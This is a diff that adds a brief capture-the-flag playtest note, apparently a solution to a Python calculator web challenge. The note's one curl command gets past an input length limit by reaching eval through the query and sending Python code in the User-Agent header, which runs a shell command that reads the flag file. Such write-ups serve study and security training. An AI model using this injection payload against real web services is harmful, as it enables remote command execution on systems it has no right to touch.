@@ -1,0 +1,5 @@
+Playtest by Robin_Jadoul
+
+We can sidestep the length restrictions by going for the user agent, which we can still access:
+    
+    curl 'http://127.0.0.1:8080/calc?query=g.pop.__globals__.__builtins__.eval(request.environ.HTTP_USER_AGENT)' -H 'User-Agent: int(__import__("subprocess").check_output("cat flag",shell=True).hex(), 16)'
